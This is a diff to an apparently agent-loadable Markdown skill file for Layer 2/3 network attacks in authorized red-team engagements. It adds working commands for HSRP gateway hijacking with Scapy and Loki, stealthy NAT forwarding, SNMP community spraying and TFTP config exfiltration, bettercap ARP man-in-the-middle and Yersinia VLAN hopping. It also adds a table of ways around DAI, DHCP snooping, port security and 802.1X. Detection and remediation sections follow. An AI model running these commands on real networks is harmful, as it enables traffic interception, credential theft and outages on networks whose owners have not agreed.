@@ -1,7 +1,7 @@
 ---
 name: godmode-network-attacks
 description: "Layer 2 / Layer 3 attacks for authorized internal network and red-team engagements: ARP cache poisoning and man-in-the-middle, MAC/CAM table flooding, STP root hijacking, VLAN hopping (DTP switch spoofing and 802.1Q double tagging), DHCP starvation and rogue-DHCP, DNS spoofing, and the real-world limits of SSL/TLS stripping against HSTS/HTTP-2. Covers bettercap/ettercap/Responder/Yersinia/scapy workflows, traffic interception, credential capture, and pivoting from a switch port to intra-segment traffic. Load when you have a wired foothold (drop box, NAC bypass, rogue laptop) on a LAN and need to intercept, redirect, or escalate within the broadcast/switched domain."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: network
 surface: "Switched/routed LAN (Layer 2 / Layer 3)"
@@ -50,6 +50,9 @@ tools:
   - scapy
   - dnsmasq
   - macof
+  - loki
+  - snmpwalk
+  - onesixtyone
 prerequisites:
   - godmode-rules-of-engagement
 related:
@@ -81,6 +84,22 @@ sources:
   - title: "NetworkLessons — VLAN hopping"
     url: "https://networklessons.com/switching/vlan-hopping"
     kind: blog
+  - title: "Synacktiv — NTLM reflection is dead, long live NTLM reflection (CVE-2025-33073)"
+    url: "https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025"
+    date: "2025-07"
+    kind: research
+  - title: "Casterbyte — FHRP Nightmare: pentesting redundancy systems (HSRP/GLBP/VRRP)"
+    url: "https://medium.com/@casterbyte/fhrp-nightmare-pentesting-redundancy-systems-like-a-devil-aeeb7d40e766"
+    kind: writeup
+  - title: "HackTricks — GLBP & HSRP Attacks"
+    url: "https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-network/glbp-and-hsrp-attacks"
+    kind: research
+  - title: "HackTricks — Pentesting SNMP"
+    url: "https://book.hacktricks.xyz/network-services-pentesting/pentesting-snmp"
+    kind: research
+  - title: "bettercap caplets (hstshijack and scripted MITM)"
+    url: "https://github.com/bettercap/caplets"
+    kind: tool
 ---
 
 # Layer 2 / Layer 3 Network Attacks — Authorized Internal Testing
@@ -243,6 +262,39 @@ sudo bettercap -iface eth0 -eval \
 
 DNSSEC validation, DoH/DoT clients, and pinned resolvers defeat this for those flows — confirm the target actually uses the LAN resolver.
 
+### FHRP hijack (HSRP / VRRP / GLBP) — steal the gateway role
+
+First-hop redundancy protocols elect an active router for a virtual gateway IP. The election is priority-based and, by default, weakly or un-authenticated — so announcing a *higher priority* makes you the active gateway and routes the segment's egress through your box (a clean, switch-level MITM that doesn't touch ARP). HSRP's default is plaintext auth with the password `cisco`; VRRP often runs with no auth or plaintext; GLBP similarly. Where MD5 auth is set, you can still capture it and crack offline.
+
+```bash
+# Loki (FHRP attack framework) — announce priority/weight 255 to win the election
+sudo loki_gtk.py            # GUI: select HSRP/GLBP/VRRP, inject with max priority
+# Scapy HSRP coup (priority 255, group 1, auth 'cisco')
+sudo python3 -c "from scapy.all import *; \
+ send(IP(dst='224.0.0.2')/UDP(sport=1985,dport=1985)/HSRP(group=1,priority=255,virtualIP='10.0.0.1')/HSRPmd5(),loop=1,inter=3)"
+# After becoming active gateway: enable forwarding + SNAT so victims still reach upstream (stay stealthy)
+sudo sysctl -w net.ipv4.ip_forward=1
+sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE
+# Crack captured HSRP MD5 auth offline
+#   tcpdump -> extract hash -> john/hashcat
+```
+
+Full FHRP recipes (VRRP/GLBP variants, hash extraction) are in [`arsenal.md`](arsenal.md). Mitigated by FHRP MD5/key-chain auth **plus** ACLs restricting the multicast groups (224.0.0.2 HSRP/VRRP, 224.0.0.102 HSRPv2) to legitimate routers.
+
+### SNMP abuse — read/write the network's config over UDP
+
+Legacy SNMP (v1/v2c) authenticates with a cleartext *community string* and no encryption. A guessable community (`public`, `private`, vendor defaults) lets you read the device config, routing/ARP tables, and interface data — and with a RW community, rewrite config (e.g. TFTP-exfil the running-config from a Cisco device).
+
+```bash
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt 10.0.0.0/24
+snmpwalk -v2c -c public 10.0.0.1                     # full MIB dump
+snmp-check -c public 10.0.0.1                        # parsed hosts/users/routes
+# RW community: pull Cisco running-config via TFTP (classic)
+snmpset -v2c -c private 10.0.0.1 1.3.6.1.4.1.9.9.96.1.1.1.1.14.111 i 1 ...  # see arsenal.md
+```
+
+SNMPv3 (authPriv) defeats this. Full SNMP enumeration + config-exfil chains are in [`arsenal.md`](arsenal.md).
+
 ### SSL/TLS stripping — the honest 2026 reality
 
 Classic `sslstrip` downgraded HTTPS→HTTP by rewriting links on-path. Against modern targets it **mostly fails**:
@@ -259,18 +311,66 @@ sudo bettercap -iface eth0 -caplet hstshijack/hstshijack
 
 ---
 
+## Command Arsenal
+
+The curated commands above cover the common path. The **full, copy-paste arsenal** — passive recon one-liners, every ARP/DHCP/DNS MITM variant across bettercap/ettercap/arpspoof/scapy, the complete VLAN-hopping and STP/FHRP (HSRP/VRRP/GLBP) toolset, SNMP enumeration and config-exfil, `macof`/CAM-flood, and bettercap caplet orchestration — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the exhaustive set for a specific primitive. A high-signal selection:
+
+```bash
+# Passive topology leak harvest (no emissions)
+sudo bettercap -iface eth0 -eval "net.probe off; net.recon on; events.stream on"
+sudo tcpdump -i eth0 -nn -v -s0 'ether[20:2]==0x2000 or (vlan and ether proto 0x88cc)'   # CDP + LLDP
+
+# Targeted bidirectional ARP MITM (client <-> gateway only — never the whole /24)
+sudo bettercap -iface eth0 -eval "set arp.spoof.targets 10.0.0.50; set arp.spoof.fullduplex true; arp.spoof on; net.sniff on"
+
+# VLAN hop via DTP switch-spoof, then address the target VLAN
+sudo yersinia dtp -attack 1 -interface eth0
+sudo ip link add link eth0 name eth0.20 type vlan id 20 && sudo dhclient eth0.20
+
+# FHRP gateway takeover (HSRP) + egress NAT so nobody notices
+sudo loki_gtk.py   # inject HSRP priority 255
+sudo sysctl -w net.ipv4.ip_forward=1 && sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE
+
+# SNMP community spray + MIB walk
+onesixtyone -c community.txt 10.0.0.0/24 && snmpwalk -v2c -c public 10.0.0.1
+```
+
+## Bypass Playbook & OPSEC
+
+Each modern L2 defense has a tell and, sometimes, a way around it. The **full bypass matrix** — DAI/DHCP-snooping/port-security/BPDU-guard/802.1X evasion, each tied to the control it defeats and the observable it leaves — is in [`bypasses.md`](bypasses.md). Headlines:
+
+| Defense | How it blocks you | Bypass / pivot |
+|---|---|---|
+| **Dynamic ARP Inspection (DAI)** | drops forged ARP not in the DHCP-snooping binding table | obtain a real DHCP lease first (your binding becomes "legit"); or pivot to **rogue DHCP/DNS** or IPv6 (`godmode-ipv6-attacks`) which DAI never sees |
+| **DHCP snooping** | drops rogue OFFERs on untrusted ports | pivot to **DHCPv6/RA** (rarely guarded — `godmode-ipv6-attacks`); or ARP MITM instead |
+| **Port security** (MAC limit, sticky) | err-disables the port on MAC flood | don't flood — use targeted ARP/FHRP MITM which needs only your one MAC |
+| **BPDU Guard / Root Guard** | err-disables on any BPDU from an edge port | skip STP entirely; it's a loud, low-yield attack on hardened nets |
+| **802.1X / NAC** | unauthenticated port stays in guest/quarantine VLAN | MAC-auth-bypass (clone a printer/VoIP MAC seen in CDP/LLDP); or bridge through an already-authenticated device (`nac_bypass` transparent bridge) |
+| **DTP disabled / `nonegotiate`** | no trunk to negotiate | double-tagging may still reach one VLAN one-way; else no VLAN hop |
+
+OPSEC rules of engagement:
+- **Never black-hole.** Enable `ip_forward` (and SNAT for FHRP) *before* taking an on-path role; stale ARP/FHRP state = production outage.
+- **Go targeted, not broadcast.** Subnet-wide ARP poisoning and MAC floods are both an IDS magnet and an outage risk; a two-host MITM is quiet.
+- **Name-resolution poisoning is quieter than ARP** on Windows segments — prefer `godmode-relay-poisoning`/`godmode-ipv6-attacks` when the goal is credentials.
+- **Time-box and restore.** `arp.spoof off`, stop `dnsmasq`, withdraw FHRP priority, disable forwarding — document teardown.
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep this table dated and sourced; refresh on every `last_verified` bump.
 
 | Date | Technique | Applies to | Notes / Source |
 |---|---|---|---|
+| 2025-06 | **CVE-2025-33073** — NTLM reflection over SMB: coerce a host to authenticate to a crafted name carrying marshalled target info (CMTI), reflect the auth back → **SYSTEM** on any host **not enforcing SMB signing** | Windows clients/servers w/o SMB signing (DCs enforce it by default) | Patched 2025-06-10; **CISA KEV / exploited in wild**; Synacktiv showed the fix is *incomplete* (only blocks CMTI in the SMB client — RPC/DCOM, HTTP, and arbitrary-TCP-port SMB paths remain). Pair L2/coercion position here with relay in `godmode-relay-poisoning` (Synacktiv) |
+| 2024-10 | **CVE-2024-43532** — Remote Registry (WinReg) client falls back from SMB to a legacy RPC transport, exposing NTLM for relay (e.g. to AD CS) | Unpatched Windows (all versions) | Akamai/Stiv Kupchik; CVSS 8.8; needed a custom TCP RPC relay server atop ntlmrelayx (Akamai, Oct 2024) |
+| ongoing | **FHRP gateway hijack (HSRP/VRRP/GLBP)** via superior priority/weight (255) → switch-level egress MITM without ARP | LANs using default/weak FHRP auth (HSRP default pw `cisco`) | Loki/Scapy injection; capture + crack MD5 auth where set (Casterbyte "FHRP Nightmare"; HackTricks) |
 | ongoing | **IPv6 rogue-DHCPv6/RA MITM (mitm6)** often bypasses IPv4-era defenses | Dual-stack Windows LANs | DHCP snooping/DAI rarely cover IPv6 — see `godmode-ipv6-attacks` (Fox-IT) |
 | ongoing | **Name-resolution poisoning > ARP** for stealth | Windows segments | LLMNR/NBT-NS/mDNS poisoning avoids L2 noise — `godmode-relay-poisoning` (MITRE T1557.001) |
-| ongoing | **bettercap caplets** (`hstshijack`, scripted ARP+DNS+sniff) | Modern LANs | Scriptable, lower-footprint MITM orchestration (bettercap docs) |
+| ongoing | **bettercap caplets** (`hstshijack`, scripted ARP+DNS+sniff) | Modern LANs | Scriptable, lower-footprint MITM orchestration (bettercap caplets) |
 | legacy-but-live | **DTP switch spoofing & double tagging** still work on default/legacy configs | Unhardened Cisco/other switches | VLAN hopping persists where DTP auto and native-VLAN hygiene are absent (NetworkLessons) |
 
-SSL strip is largely dead against HSTS-preloaded sites — do not report it as broadly exploitable without demonstrating a real downgrade.
+SSL strip is largely dead against HSTS-preloaded sites — do not report it as broadly exploitable without demonstrating a real downgrade. Before citing any CVE, confirm the number and affected builds against the vendor advisory (MSRC) — do not cite from memory.
 
 ---
 
@@ -291,7 +391,10 @@ SSL strip is largely dead against HSTS-preloaded sites — do not report it as b
 - **VLAN hopping:** DTP negotiation on access ports, unexpected trunk formation, frames with 802.1Q tags arriving on access ports.
 - **Rogue DHCP:** two DHCP servers answering; DHCP snooping drops/logs on untrusted ports; clients with unexpected gateway/DNS.
 - **DNS spoofing:** answers from the wrong source IP/TTL anomalies; mismatched responses vs. the authoritative resolver.
-- **Hunt queries:** switch logs for `%PORT_SECURITY`, `%SPANTREE-2-ROOTGUARD`, `%DHCP_SNOOPING`, `%DAI`; NDR baselines for new MAC/IP bindings and bidirectional flow asymmetry.
+- **FHRP hijack:** HSRP/VRRP/GLBP coup/resign events in router logs, active-router flaps, a new speaker on 224.0.0.2/224.0.0.102/224.0.0.18 with priority 255; gratuitous ARP for the virtual IP from a non-router MAC.
+- **SNMP abuse:** bursts of GET/GETNEXT from a non-NMS host, community-string guessing (many auth failures on UDP 161), unexpected SNMP SET / TFTP config pulls from network devices.
+- **NTLM reflection / SMB (CVE-2025-33073):** a host receiving SMB auth *from itself* via a coerced callback; SMB sessions to hosts with signing off; coercion RPC (MS-EFSR/MS-RPRN/MS-DFSNM) inbound to servers — correlate with `godmode-relay-poisoning` detections and Windows Event IDs 4624 (type 3) from unexpected sources.
+- **Hunt queries:** switch logs for `%PORT_SECURITY`, `%SPANTREE-2-ROOTGUARD`, `%DHCP_SNOOPING`, `%DAI`, `%HSRP`/`%VRRP` state changes; NDR baselines for new MAC/IP bindings and bidirectional flow asymmetry; SMB-signing "not required" inventory as a standing control gap.
 
 ## Remediation
 
@@ -301,6 +404,9 @@ SSL strip is largely dead against HSTS-preloaded sites — do not report it as b
 - **BPDU Guard + Root Guard** on access/edge ports — kills STP hijack.
 - **Disable DTP** (`switchport mode access`, `switchport nonegotiate`); set the **native VLAN to an unused VLAN** and tag it; prune VLANs on trunks — kills VLAN hopping.
 - **802.1X / NAC** to authenticate ports; **encrypt everything** (TLS, SMB signing, LDAP channel binding); **HSTS preload** public domains.
+- **Require SMB signing everywhere** and patch CVE-2025-33073 — the reflection path yields SYSTEM on any unsigned host from an on-path/coercion position.
+- **Authenticate FHRP** (HSRP/VRRP/GLBP MD5 key-chains) and ACL the FHRP multicast groups to legitimate router interfaces — kills gateway-role takeover.
+- **SNMPv3 (authPriv) only**; remove v1/v2c and default communities; ACL UDP 161/162 to the NMS; make configs read-only over SNMP.
 - **Private VLANs / microsegmentation** to shrink the broadcast domain and blast radius.
 
 ## Engagement Cheatsheet
@@ -331,8 +437,11 @@ sudo sysctl -w net.ipv4.ip_forward=1
 ## Key References
 
 - MITRE ATT&CK: T1557 (AiTM), T1557.002 (ARP poisoning), T1557.003 (DHCP spoofing), T1040 (sniffing), T1498 (NetDoS); CWE-300/290/294; CAPEC-94/141/142.
-- bettercap — https://www.bettercap.org/
+- bettercap — https://www.bettercap.org/ ; caplets — https://github.com/bettercap/caplets
 - Yersinia — https://github.com/tomac/yersinia
 - Wikipedia — VLAN hopping — https://en.wikipedia.org/wiki/VLAN_hopping
 - NetworkLessons — VLAN hopping — https://networklessons.com/switching/vlan-hopping
-- HackTricks — Pentesting Network — https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-network
+- HackTricks — Pentesting Network, GLBP & HSRP, SNMP — https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-network
+- Synacktiv — CVE-2025-33073 NTLM reflection analysis — https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025
+- Casterbyte — FHRP Nightmare (HSRP/GLBP/VRRP) — https://medium.com/@casterbyte/fhrp-nightmare-pentesting-redundancy-systems-like-a-devil-aeeb7d40e766
+- Companion files: `arsenal.md` (full command set), `bypasses.md` (L2 defense evasion)
